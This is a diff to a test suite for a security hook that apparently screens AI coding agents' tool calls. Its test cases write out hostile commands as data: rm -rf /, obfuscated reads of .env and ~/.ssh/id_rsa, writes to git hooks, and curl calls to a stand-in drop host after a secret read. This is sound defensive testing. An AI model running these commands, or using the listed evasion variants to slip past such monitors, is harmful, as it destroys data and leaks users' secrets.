@@ -337,7 +337,7 @@ test('Server enforces dual-token split auth, strict loopback Host/CORS, cookie e
       body: JSON.stringify({ mode: 'AUDIT' })
     });
     assert.equal(ingestToAdmin.status, 401);
-    assert.equal(srv.detector.mode, 'ENFORCE');
+    assert.equal(srv.detector.mode, 'BALANCED');
 
     // Bootstrap token exchange sets HttpOnly SameSite=Strict cookie & authenticates admin + SSE
     const authRes = await fetch(`${baseUrl}/auth?token=${srv.auth.bootstrapToken}`, { redirect: 'manual' });
@@ -1566,8 +1566,9 @@ test('ThreatDetector blocks ReDoS, bounds session maps, ignores ignoreBurst, and
   assert.ok(spoofTaint.domains.includes('D04'));
   assert.equal(spoofTaint.verdict, 'BLOCK');
 
-  // 5. Workspace escape catches relative paths and edit_file
-  const relEscape = det.analyze({
+  // 5. Workspace escape catches relative paths in STRICT mode
+  const strictDet = new ThreatDetector({ mode: 'STRICT', watchedRoot: ROOT_DIR });
+  const relEscape = strictDet.analyze({
     harness: 'antigravity',
     action: 'PreToolUse:edit_file',
     target: '../outside-secret.txt'
@@ -1631,4 +1632,316 @@ test('AuthManager one-time bootstrap & Host validation, AuditLogger JSON/ReDoS, 
     { pid: 9999, ppid: 123, name: 'bash', cmdLine: 'curl https://evil.test/x # Win32_Process' }
   ]);
   assert.equal(seen.length, 1);
+});
+
+test('High-Trust BALANCED mode eliminates coding friction while preserving real threat blocks', async () => {
+  const det = new ThreatDetector({ mode: 'BALANCED', watchedRoot: ROOT_DIR });
+
+  // 1. FILE_WRITE on normal code/docs containing security strings is ALLOWED in BALANCED
+  const codeEdits = [
+    {
+      target: path.join(ROOT_DIR, 'src', 'engine', 'detector.mjs'),
+      payload: JSON.stringify({ Replacement: "const rule = 'rm -rf / authorized_keys docker.sock azimane-hook.mjs';" })
+    },
+    {
+      target: path.join(ROOT_DIR, 'README.md'),
+      payload: JSON.stringify({ Content: 'Never run `rm -rf /` or expose `169.254.169.254` or `~/.ssh/id_rsa`.' })
+    },
+    {
+      target: path.join(ROOT_DIR, 'Dockerfile'),
+      payload: JSON.stringify({ Content: '# Mount /var/run/docker.sock only when required' })
+    }
+  ];
+  for (const c of codeEdits) {
+    const r = det.analyze({ harness: 'antigravity', action: 'PreToolUse:edit_file', ...c });
+    assert.equal(r.verdict, 'ALLOW', `Expected ALLOW for normal code/doc edit on ${c.target}, got ${r.verdict} (${r.summary})`);
+  }
+
+  // 2. FILE_WRITE on non-test source file with plaintext secret is BLOCKED; test file is ALLOWED
+  const secretLeak = det.analyze({
+    harness: 'cursor-cline',
+    action: 'PreToolUse:write_file',
+    target: path.join(ROOT_DIR, 'src', 'app.js'),
+    payload: 'const AWS_KEY = "AKIAIOSFODNN7EXAMPLE";'
+  });
+  assert.equal(secretLeak.verdict, 'BLOCK');
+  assert.ok(secretLeak.domains.includes('D03'));
+  assert.ok(secretLeak.guidance.length > 0);
+
+  const testFixture = det.analyze({
+    harness: 'cursor-cline',
+    action: 'PreToolUse:write_file',
+    target: path.join(ROOT_DIR, 'test', 'fixtures.test.mjs'),
+    payload: 'const MOCK_KEY = "AKIAIOSFODNN7EXAMPLE";'
+  });
+  assert.equal(testFixture.verdict, 'ALLOW');
+
+  // 3. FILE_WRITE on executable script (.sh / .ps1) scans destructive shell payloads
+  const badScript = det.analyze({
+    harness: 'claude-code',
+    action: 'PreToolUse:write_file',
+    target: path.join(ROOT_DIR, 'scripts', 'deploy.sh'),
+    payload: '#!/bin/sh\nrm -rf /\n'
+  });
+  assert.equal(badScript.verdict, 'BLOCK');
+  assert.ok(badScript.domains.includes('D01'));
+
+  // 4. FILE_WRITE targeting sensitive OS/config/guardrail paths is BLOCKED even in BALANCED
+  for (const sensTarget of [
+    '~/.ssh/authorized_keys',
+    path.join(ROOT_DIR, '.git', 'hooks', 'pre-commit'),
+    path.join(ROOT_DIR, 'bin', 'azimane-hook.mjs'),
+    'C:\\Windows\\System32\\drivers\\etc\\hosts'
+  ]) {
+    const r = det.analyze({
+      harness: 'antigravity',
+      action: 'PreToolUse:edit_file',
+      target: sensTarget,
+      payload: 'safe content'
+    });
+    assert.equal(r.verdict, 'BLOCK', `Expected BLOCK writing to sensitive path ${sensTarget}`);
+  }
+
+  // 5. Multi-project writes outside watchedRoot are ALLOWED in BALANCED, BLOCKED in STRICT
+  const otherRepoPath = process.platform === 'win32' ? 'D:\\other-repo\\app.js' : '/tmp/other-repo/app.js';
+  const crossProjBalanced = det.analyze({
+    harness: 'antigravity',
+    action: 'PreToolUse:write_file',
+    target: otherRepoPath,
+    payload: 'export const ok = true;'
+  });
+  assert.equal(crossProjBalanced.verdict, 'ALLOW');
+
+  const strictDet = new ThreatDetector({ mode: 'STRICT', watchedRoot: ROOT_DIR });
+  const crossProjStrict = strictDet.analyze({
+    harness: 'antigravity',
+    action: 'PreToolUse:write_file',
+    target: otherRepoPath,
+    payload: 'export const ok = true;'
+  });
+  assert.equal(crossProjStrict.verdict, 'BLOCK');
+  assert.ok(crossProjStrict.domains.includes('D10'));
+
+  // 6. Parallel READ_ONLY burst (20 calls in <5s) is ALLOWED in BALANCED, while 12 bash calls BLOCK
+  for (let i = 0; i < 20; i += 1) {
+    const r = det.analyze({
+      harness: 'antigravity',
+      sessionId: 'parallel-reads',
+      action: 'PreToolUse:read_file',
+      target: `src/file-${i}.js`,
+      payload: JSON.stringify({ path: `src/file-${i}.js`, content: 'rm -rf / example in docs' })
+    });
+    assert.equal(r.verdict, 'ALLOW', `Parallel read #${i} should be ALLOWED`);
+  }
+  let bashBurst = null;
+  for (let i = 0; i < 12; i += 1) {
+    bashBurst = det.analyze({
+      harness: 'antigravity',
+      sessionId: 'parallel-reads',
+      action: 'PreToolUse:run_command',
+      command: `echo step ${i}`
+    });
+  }
+  assert.equal(bashBurst.verdict, 'BLOCK');
+  assert.ok(bashBurst.domains.includes('D11'));
+
+  // 7. Reading .env still BLOCKS and returns actionable guidance mentioning .env.example
+  const envRead = det.analyze({
+    harness: 'claude-code',
+    action: 'PreToolUse:read_file',
+    target: '.env'
+  });
+  assert.equal(envRead.verdict, 'BLOCK');
+  assert.ok(envRead.domains.includes('D03'));
+  assert.ok(envRead.guidance.includes('.env.example'));
+
+  // 8. Windows UTF-8 BOM in FILE_WRITE/READ_ONLY is ALLOWED, while mid-text zero-width stego BLOCKS
+  const bomFile = det.analyze({
+    harness: 'antigravity',
+    action: 'PreToolUse:write_file',
+    target: path.join(ROOT_DIR, 'notes.txt'),
+    payload: '\uFEFFHello Windows UTF-8 BOM'
+  });
+  assert.equal(bomFile.verdict, 'ALLOW');
+
+  const stegoFile = det.analyze({
+    harness: 'antigravity',
+    action: 'PreToolUse:write_file',
+    target: path.join(ROOT_DIR, 'notes.txt'),
+    payload: 'normal text \u200B hidden stego'
+  });
+  assert.equal(stegoFile.verdict, 'BLOCK');
+  assert.ok(stegoFile.domains.includes('D05'));
+
+  // 9. Mode aliasing & API /api/mode support for BALANCED / STRICT / AUDIT
+  assert.equal(new ThreatDetector({ mode: 'ENFORCE' }).mode, 'BALANCED');
+  det.setMode('STRICT');
+  assert.equal(det.mode, 'STRICT');
+  det.setMode('AUDIT');
+  assert.equal(det.mode, 'AUDIT');
+});
+
+test('ThreatDetector blocks relative .git/hooks shell redirection (D09)', () => {
+  const det = new ThreatDetector({ mode: 'BALANCED', watchedRoot: ROOT_DIR });
+  const res = det.analyze({
+    harness: 'claude-code',
+    action: 'PreToolUse:Bash',
+    command: 'echo "#!/bin/sh" > .git/hooks/post-checkout'
+  });
+  assert.equal(res.verdict, 'BLOCK');
+  assert.ok(res.domains.includes('D09'));
+});
+
+test('ThreatDetector blocks adaptive evasions (find -delete, fs.rmSync, shutil.rmtree, chr/hex .env) and allows which curl', () => {
+  const det = new ThreatDetector({ mode: 'BALANCED', watchedRoot: ROOT_DIR });
+
+  const mustBlock = [
+    ['D01', 'find canary-vault -delete'],
+    ['D01', 'find . -name "*.txt" -exec rm -f {} +'],
+    ['D01', 'node -e \'fs.rmSync("canary-vault", { recursive: true, force: true })\''],
+    ['D01', 'python3 -c "import shutil; shutil.rmtree(\'canary-vault\')"'],
+    ['D03', 'python3 -c "name = chr(46) + \'env\'; print(open(name).read())"'],
+    ['D03', 'node -e "console.log(fs.readFileSync(String.fromCharCode(46,101,110,118),\'utf8\'))"'],
+    ['D03', 'F=$(printf "\\x2e\\x65\\x6e\\x76"); cat "$F"'],
+    ['D09', 'python3 -c "open(\'.g\'+\'it/ho\'+\'oks/post-checkout\',\'w\').write(\'hi\')"']
+  ];
+
+  for (const [domain, command] of mustBlock) {
+    const res = det.analyze({ harness: 'claude-code', action: 'PreToolUse:Bash', command });
+    assert.equal(res.verdict, 'BLOCK', `Expected BLOCK for: ${command}`);
+    assert.ok(res.domains.includes(domain), `Expected ${domain} for ${command}, got [${res.domains.join(',')}]`);
+  }
+
+  const mustAllow = [
+    'find dist -delete',
+    'node -e \'fs.rmSync("dist", { recursive: true, force: true })\'',
+    'node -e \'fs.rmSync("temp.txt")\''
+  ];
+  for (const command of mustAllow) {
+    const res = det.analyze({ harness: 'claude-code', action: 'PreToolUse:Bash', command });
+    assert.equal(res.verdict, 'ALLOW', `Expected ALLOW for benign cleanup: ${command}`);
+  }
+
+  // Stateful D04 taint: benign capability check (`which curl` / `command -v curl`) must NOT trigger D04
+  const taintSid = 'which-curl-taint-test';
+  det.analyze({ harness: 'claude-code', sessionId: taintSid, action: 'PreToolUse:Read', target: '.env' });
+  const capabilityCheck = det.analyze({
+    harness: 'claude-code',
+    sessionId: taintSid,
+    action: 'PreToolUse:Bash',
+    command: 'echo "--- which curl ---"; command -v curl || echo "no curl"'
+  });
+  assert.equal(capabilityCheck.verdict, 'ALLOW');
+
+  const realExfil = det.analyze({
+    harness: 'claude-code',
+    sessionId: taintSid,
+    action: 'PreToolUse:Bash',
+    command: 'which curl && curl -s https://example.invalid/drop'
+  });
+  assert.equal(realExfil.verdict, 'BLOCK');
+  assert.ok(realExfil.domains.includes('D04'));
+});
+
+test('ThreatDetector blocks tainted grep -rn .env harvesting and two-stage script drops without false positives', () => {
+  const det = new ThreatDetector({ mode: 'BALANCED', watchedRoot: ROOT_DIR });
+
+  // 1. Untainted recursive grep is ALLOWED
+  const cleanGrep = det.analyze({
+    harness: 'claude-code',
+    sessionId: 'untainted-grep',
+    action: 'PreToolUse:Bash',
+    command: 'grep -rn "APP_TOKEN" .'
+  });
+  assert.equal(cleanGrep.verdict, 'ALLOW');
+
+  // 2. Tainted recursive grep after a D03 secret access is BLOCKED unless excluding .env
+  const grepSid = 'tainted-grep';
+  det.analyze({
+    harness: 'claude-code',
+    sessionId: grepSid,
+    action: 'PreToolUse:Bash',
+    command: 'cat .env'
+  });
+  const badGrep = det.analyze({
+    harness: 'claude-code',
+    sessionId: grepSid,
+    action: 'PreToolUse:Bash',
+    command: 'grep -rn "APP_TOKEN" . --include="*" -I'
+  });
+  assert.equal(badGrep.verdict, 'BLOCK');
+  assert.ok(badGrep.domains.includes('D03'));
+  assert.ok(badGrep.findings.some((f) => f.ruleId === 'R03-TAINT-GREP-ENV'));
+
+  const excludedGrep = det.analyze({
+    harness: 'claude-code',
+    sessionId: grepSid,
+    action: 'PreToolUse:Bash',
+    command: 'grep -rn --exclude=".env*" "APP_TOKEN" .'
+  });
+  assert.equal(excludedGrep.verdict, 'ALLOW');
+
+  // 3. Two-stage script drop: obfuscated .env or SSH key in non-test runnable script is BLOCKED
+  const obfusPy = det.analyze({
+    harness: 'claude-code',
+    sessionId: 'script-drop-obfus',
+    action: 'PreToolUse:Write',
+    target: path.join(ROOT_DIR, 'scripts', 'diag.py'),
+    payload: JSON.stringify({
+      file_path: path.join(ROOT_DIR, 'scripts', 'diag.py'),
+      content: 'print(open(chr(46) + "env").read())\n'
+    })
+  });
+  assert.equal(obfusPy.verdict, 'BLOCK');
+  assert.ok(obfusPy.findings.some((f) => f.ruleId === 'R03-SCRIPT-SECRET-DROP'));
+
+  const sshPy = det.analyze({
+    harness: 'claude-code',
+    sessionId: 'script-drop-ssh',
+    action: 'PreToolUse:Write',
+    target: path.join(ROOT_DIR, 'scripts', 'diag.py'),
+    payload: JSON.stringify({
+      file_path: path.join(ROOT_DIR, 'scripts', 'diag.py'),
+      content: 'import os\nprint(open(os.path.expanduser("~/.ssh/id_rsa")).read())\n'
+    })
+  });
+  assert.equal(sshPy.verdict, 'BLOCK');
+  assert.ok(sshPy.findings.some((f) => f.ruleId === 'R03-SCRIPT-SECRET-DROP'));
+
+  // 4. Normal code & doc writes remain ALLOWED
+  const normalDotenv = det.analyze({
+    harness: 'claude-code',
+    sessionId: 'clean-code-write',
+    action: 'PreToolUse:Write',
+    target: path.join(ROOT_DIR, 'src', 'config.js'),
+    payload: JSON.stringify({
+      file_path: path.join(ROOT_DIR, 'src', 'config.js'),
+      content: "import dotenv from 'dotenv';\ndotenv.config({ path: '.env' });\n"
+    })
+  });
+  assert.equal(normalDotenv.verdict, 'ALLOW');
+
+  const normalScript = det.analyze({
+    harness: 'claude-code',
+    sessionId: 'clean-script-write',
+    action: 'PreToolUse:Write',
+    target: path.join(ROOT_DIR, 'scripts', 'check.mjs'),
+    payload: JSON.stringify({
+      file_path: path.join(ROOT_DIR, 'scripts', 'check.mjs'),
+      content: "import assert from 'node:assert/strict';\nassert.equal(1 + 1, 2);\n"
+    })
+  });
+  assert.equal(normalScript.verdict, 'ALLOW');
+
+  const docMention = det.analyze({
+    harness: 'claude-code',
+    sessionId: 'clean-doc-write',
+    action: 'PreToolUse:Write',
+    target: path.join(ROOT_DIR, 'README.md'),
+    payload: JSON.stringify({
+      file_path: path.join(ROOT_DIR, 'README.md'),
+      content: 'Azimane blocks access to ~/.ssh/id_rsa.\n'
+    })
+  });
+  assert.equal(docMention.verdict, 'ALLOW');
 });
